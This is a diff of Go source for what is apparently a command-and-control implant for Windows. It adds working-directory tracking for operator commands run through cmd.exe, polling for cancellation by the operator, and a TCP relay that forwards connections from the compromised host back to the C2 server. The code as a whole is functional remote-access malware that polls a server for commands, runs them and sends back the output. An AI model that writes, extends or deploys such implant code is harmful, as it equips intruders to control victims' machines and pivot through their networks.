@@ -13,10 +13,12 @@ import (
 	"io"
 	"net"
 	"net/http"
+	"net/url"
 	"os"
 	"os/exec"
 	"os/signal"
 	"runtime"
+	"strings"
 	"syscall"
 	"time"
 )
@@ -32,6 +34,7 @@ const (
 	pollInterval      = 5 * time.Second
 	reconnectDelay    = 10 * time.Second
 	cmdTimeout        = 60 * time.Second
+	cwdMarker         = "ALPAC2CWD"
 )
 
 // ─────────────────── Types ───────────────────
@@ -50,6 +53,7 @@ type registerResp struct {
 type task struct {
 	ID      string `json:"id"`
 	Command string `json:"command"`
+	CWD     string `json:"cwd"`
 }
 
 type taskResult struct {
@@ -57,6 +61,7 @@ type taskResult struct {
 	Status string `json:"status"`
 	Output string `json:"output,omitempty"`
 	Error  string `json:"error,omitempty"`
+	NewCWD string `json:"new_cwd,omitempty"`
 }
 
 // ─────────────────── HTTP ────────────────────
@@ -118,11 +123,9 @@ func gatherInfo() registerReq {
 	if v := os.Getenv("OS"); v != "" {
 		osVersion = v
 	}
-	// Try to get Windows version from registry via systeminfo (best-effort)
 	ctx, cancel := context.WithTimeout(context.Background(), 5*time.Second)
 	defer cancel()
-	out, err := exec.CommandContext(ctx, "cmd", "/C",
-		"ver").Output()
+	out, err := exec.CommandContext(ctx, "cmd", "/C", "ver").Output()
 	if err == nil && len(out) > 0 {
 		osVersion = string(bytes.TrimSpace(out))
 	}
@@ -144,9 +147,74 @@ func localIP() string {
 	return conn.LocalAddr().(*net.UDPAddr).IP.String()
 }
 
+// ─────────────────── CWD helpers ─────────────────────
+
+// buildWrappedCmd prepares a CMD command so every task starts from the
+// tab-specific CWD and then reports the resulting CWD back to the server.
+//
+// Keep this as a single cmd.exe line. Do NOT wrap the operator command in
+// parentheses: `(dir C:\)` is parsed incorrectly by cmd.exe because the
+// closing parenthesis is treated as part of the path. This broke commands like
+// `dir C:\` and could poison the stored CWD for later tasks.
+func buildWrappedCmd(command, cwd string) string {
+	command = strings.TrimSpace(command)
+	if command == "" {
+		command = "cd"
+	}
+
+	// Force the CWD marker onto its own line. The extra `echo.` mirrors the Linux
+	// implant behavior of inserting a newline before the marker, which keeps
+	// parseCWD from eating real command output when a command does not end in \n.
+	suffix := " & echo. & echo " + cwdMarker + "%CD%"
+
+	if cwd != "" {
+		// The CWD value comes from our own previous %CD% marker, but strip quotes
+		// before embedding it between quotes. Use `&` instead of `&&` so a stale or
+		// invalid stored CWD does not prevent simple recovery commands like whoami.
+		safeCWD := strings.ReplaceAll(cwd, `"`, "")
+		return `cd /d "` + safeCWD + `" 2>NUL & ` + command + suffix
+	}
+
+	return command + suffix
+}
+
+// parseCWD strips the ALPAC2CWD marker line from output and returns it.
+func parseCWD(output string) (cleaned, newCWD string) {
+	// Normalize line endings first. Windows cmd output is usually CRLF, while the
+	// server/dashboard handle LF fine.
+	output = strings.ReplaceAll(output, "\r\n", "\n")
+	output = strings.ReplaceAll(output, "\r", "\n")
+
+	lines := strings.Split(output, "\n")
+	var keep []string
+	for _, line := range lines {
+		bare := strings.TrimSpace(line)
+		if strings.HasPrefix(bare, cwdMarker) {
+			newCWD = strings.TrimSpace(strings.TrimPrefix(bare, cwdMarker))
+			continue
+		}
+		keep = append(keep, line)
+	}
+
+	cleaned = strings.TrimRight(strings.Join(keep, "\n"), "\n")
+	return
+}
+
 // ─────────────────── Command execution ───────────────
 
-func executeCommand(command string) (status, output, errOutput string) {
+func (imp *implant) isTaskCancelled(taskID string) bool {
+	body, err := get("/api/tasks/" + taskID + "/status")
+	if err != nil {
+		return false
+	}
+	var resp map[string]string
+	if err := json.Unmarshal(body, &resp); err != nil {
+		return false
+	}
+	return resp["status"] == "cancelled"
+}
+
+func (imp *implant) executeCommand(taskID, command string) (status, output, errOutput string) {
 	ctx, cancel := context.WithTimeout(context.Background(), cmdTimeout)
 	defer cancel()
 
@@ -155,17 +223,96 @@ func executeCommand(command string) (status, output, errOutput string) {
 	cmd.Stdout = &stdout
 	cmd.Stderr = &stderr
 
-	runErr := cmd.Run()
+	if err := cmd.Start(); err != nil {
+		return "error", "", err.Error()
+	}
+
+	waitDone := make(chan struct{})
+	go func() {
+		ticker := time.NewTicker(3 * time.Second)
+		defer ticker.Stop()
+		for {
+			select {
+			case <-waitDone:
+				return
+			case <-ticker.C:
+				if imp.isTaskCancelled(taskID) {
+					cancel()
+					return
+				}
+			}
+		}
+	}()
+
+	runErr := cmd.Wait()
+	close(waitDone)
+
 	out := stdout.String()
 	errStr := stderr.String()
 
 	if ctx.Err() == context.DeadlineExceeded {
 		return "error", out, fmt.Sprintf("command timed out after %v", cmdTimeout)
 	}
+	if imp.isTaskCancelled(taskID) {
+		return "cancelled", out, "killed by operator"
+	}
 	if runErr != nil {
 		return "error", out, fmt.Sprintf("%v\n%s", runErr, errStr)
 	}
 	return "completed", out, errStr
+}
+
+// ─────────────────── Relay (TCP forwarder → C2) ──────
+
+const relayPrefix = "__relay__:"
+
+func c2TCPAddr() string {
+	u, err := url.Parse(C2URL)
+	if err != nil || u.Host == "" {
+		return ""
+	}
+	if u.Port() != "" {
+		return u.Host
+	}
+	if u.Scheme == "https" {
+		return u.Hostname() + ":443"
+	}
+	return u.Hostname() + ":80"
+}
+
+func relayConn(src net.Conn, dst string) {
+	defer src.Close()
+	dstConn, err := net.DialTimeout("tcp", dst, 10*time.Second)
+	if err != nil {
+		return
+	}
+	defer dstConn.Close()
+	done := make(chan struct{}, 2)
+	go func() { io.Copy(dstConn, src); done <- struct{}{} }()
+	go func() { io.Copy(src, dstConn); done <- struct{}{} }()
+	<-done
+}
+
+func startRelay(port string) error {
+	addr := c2TCPAddr()
+	if addr == "" {
+		return fmt.Errorf("cannot parse C2 address from %s", C2URL)
+	}
+	ln, err := net.Listen("tcp", ":"+port)
+	if err != nil {
+		return err
+	}
+	go func() {
+		defer ln.Close()
+		for {
+			conn, err := ln.Accept()
+			if err != nil {
+				return
+			}
+			go relayConn(conn, addr)
+		}
+	}()
+	return nil
 }
 
 // ─────────────────── Implant ─────────────────────────
@@ -225,10 +372,26 @@ func (imp *implant) processTasks() {
 	}
 	for _, t := range tasks {
 		post("/api/tasks/"+t.ID+"/start", map[string]string{})
-		status, output, errStr := executeCommand(t.Command)
-		result := taskResult{TaskID: t.ID, Status: status, Output: output}
-		if errStr != "" {
+		result := taskResult{TaskID: t.ID}
+
+		if strings.HasPrefix(t.Command, relayPrefix) {
+			port := strings.TrimPrefix(t.Command, relayPrefix)
+			if err := startRelay(port); err != nil {
+				result.Status = "error"
+				result.Error = err.Error()
+			} else {
+				result.Status = "completed"
+				result.Output = fmt.Sprintf("Relay active on :%s → %s", port, C2URL)
+			}
+		} else {
+			// Wrap command: cd into stored CWD first, then report resulting CWD
+			wrapped := buildWrappedCmd(t.Command, t.CWD)
+			status, rawOut, errStr := imp.executeCommand(t.ID, wrapped)
+			cleaned, newCWD := parseCWD(rawOut)
+			result.Status = status
+			result.Output = cleaned
 			result.Error = errStr
+			result.NewCWD = newCWD
 		}
 		post("/api/tasks/result", result)
 	}
